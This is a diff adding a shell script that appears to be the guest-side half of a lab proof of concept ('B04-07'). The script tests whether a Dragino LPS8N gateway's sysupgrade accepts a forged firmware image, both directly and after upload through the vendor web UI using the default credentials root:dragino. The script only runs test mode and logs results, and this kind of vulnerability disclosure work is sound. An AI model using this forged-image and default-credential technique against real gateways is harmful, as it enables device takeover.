@@ -1,0 +1,36 @@
+#!/bin/sh
+# Guest-side part of the B04-07 PoC. All output goes to the second serial port (poc.log on the host).
+# It only calls the vendor's own /sbin/sysupgrade with --test (never writes anything).
+exec >/dev/ttyS1 2>&1
+echo "@@ poc-start uptime=$(cut -d' ' -f1 /proc/uptime)"
+i=0
+while [ $i -lt 150 ] && [ ! -e /lab/rc-done ]; do sleep 1; i=$((i+1)); done
+echo "@@ vendor init finished after ${i}s (uptime $(cut -d' ' -f1 /proc/uptime)s)"
+echo "@@ vendor board detection on this (Malta) kernel:"
+echo "@@   system type        = $(awk -F': *' '/system type/ {print $2}' /proc/cpuinfo)"
+echo "@@   board_name file    = $(cat /tmp/sysinfo/board_name 2>&1)"
+echo "@@   ar71xx_board_name  = $(. /lib/ar71xx.sh 2>/dev/null; ar71xx_board_name)"
+# Lab stand-in for the board identity only: on a real LPS8N the AR9331 machine string is
+# "Dragino v2", which vendor /lib/ar71xx.sh maps to dragino2 (same case branch as platform.sh:177).
+mkdir -p /tmp/sysinfo && echo dragino2 > /tmp/sysinfo/board_name
+echo "@@ lab stand-in: echo dragino2 > /tmp/sysinfo/board_name -> ar71xx_board_name = $(. /lib/ar71xx.sh 2>/dev/null; ar71xx_board_name)"
+echo "@@ /proc/mtd:"; cat /proc/mtd
+echo "@@ forged image: $(wc -c < /lab/forged.bin) bytes, first bytes $(hexdump -n 4 -e '1/1 "%02x"' /lab/forged.bin), md5 $(md5sum /lab/forged.bin | cut -d' ' -f1)"
+cp /lab/forged.bin /tmp/poc-forged.bin
+head -c 65536 /dev/zero > /tmp/poc-nomagic.bin
+echo "@@ control image (no uImage magic): $(hexdump -n 4 -e '1/1 "%02x"' /tmp/poc-nomagic.bin)"
+echo "@@ begin sysupgrade -n -T /tmp/poc-forged.bin"
+sysupgrade -n -T /tmp/poc-forged.bin
+echo "@@ end sysupgrade -n -T /tmp/poc-forged.bin rc=$?"
+echo "@@ begin sysupgrade -n -T /tmp/poc-nomagic.bin"
+sysupgrade -n -T /tmp/poc-nomagic.bin
+echo "@@ end sysupgrade -n -T /tmp/poc-nomagic.bin rc=$?"
+echo "@@ poc-stage1-done"
+# The host driver now uploads the same file through the vendor web UI with root:dragino.
+i=0
+while [ $i -lt 150 ] && [ ! -s /tmp/flash.bin ]; do sleep 1; i=$((i+1)); done
+echo "@@ /tmp/flash.bin written by the web CGI after ${i}s:"; md5sum /tmp/flash.bin /lab/forged.bin
+echo "@@ begin sysupgrade -n -T /tmp/flash.bin"
+sysupgrade -n -T /tmp/flash.bin
+echo "@@ end sysupgrade -n -T /tmp/flash.bin rc=$?"
+echo "@@ poc-stage2-done"
